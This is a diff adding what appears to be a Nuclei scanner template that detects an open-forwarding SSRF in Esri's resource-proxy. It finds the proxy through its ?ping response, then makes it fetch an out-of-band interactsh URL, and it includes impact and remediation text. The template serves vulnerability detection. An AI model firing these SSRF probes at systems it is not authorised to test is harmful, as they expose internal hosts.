@@ -1,0 +1,95 @@
+id: esri-resource-proxy-open-ssrf
+
+info:
+  name: Esri Resource Proxy Open Forwarding - SSRF
+  author: pdneo
+  severity: medium
+  description: |
+    Esri resource-proxy (proxy.ashx, proxy.php or proxy.jsp, deployed next to ArcGIS API for JavaScript and Web AppBuilder apps) forwards any URL because its proxy.config has mustMatch="false" or a catch-all serverUrl. The proxy is identified from its ?ping response, then asked to forward a request to an out-of-band URL. The forwarded response is returned to the caller, so internal GIS services and other internal hosts can be read through it.
+  impact: |
+    Unauthenticated attackers can use the proxy to send requests to arbitrary internal or external hosts and read the responses, including ArcGIS services that are not reachable from the internet.
+  remediation: |
+    Set mustMatch="true" in proxy.config and list only the exact serverUrl entries the application needs, restrict allowedReferers, or remove the proxy; the Esri resource-proxy project is archived and no longer maintained.
+  reference:
+    - https://github.com/Esri/resource-proxy
+    - https://github.com/Esri/resource-proxy/blob/master/DotNet/proxy.ashx
+    - https://github.com/Esri/resource-proxy/blob/master/PHP/proxy.php
+    - https://github.com/Esri/resource-proxy/blob/master/Java/proxy.jsp
+    - https://tyrion404.vercel.app/blog/gis-proxy-ssrf-path-traversal/
+  metadata:
+    max-request: 7
+    vendor: esri
+    product: resource_proxy
+  tags: esri,arcgis,resource-proxy,proxy,ssrf,oast,misconfig,unauth,vuln
+
+flow: |
+  if (http(1)) {
+    http(2);
+  }
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}{{rp_path}}?ping"
+
+    payloads:
+      rp_path:
+        - /proxy/proxy.ashx
+        - /proxy.ashx
+        - /proxy/proxy.php
+        - /proxy.php
+        - /proxy/proxy.jsp
+        - /proxy.jsp
+    attack: batteringram
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: regex
+        part: body
+        internal: true
+        regex:
+          - '"Proxy Version"\s*:\s*"[^"]*"\s*,\s*"Configuration File"\s*:\s*"[^"]*"'
+
+      - type: status
+        internal: true
+        status:
+          - 200
+
+    extractors:
+      - type: dsl
+        name: proxy_path
+        internal: true
+        dsl:
+          - 'status_code == 200 && regex("\"Proxy Version\"\\s*:", body) ? rp_path : ""'
+
+      - type: regex
+        name: proxy_version
+        internal: true
+        part: body
+        group: 1
+        regex:
+          - '"Proxy Version"\s*:\s*"([^"]+)"'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}{{proxy_path}}?http://{{interactsh-url}}/"
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "http"
+
+      - type: word
+        part: body
+        negative: true
+        words:
+          - "Proxy has not been set up for this URL"
+
+    extractors:
+      - type: dsl
+        name: version
+        dsl:
+          - proxy_version
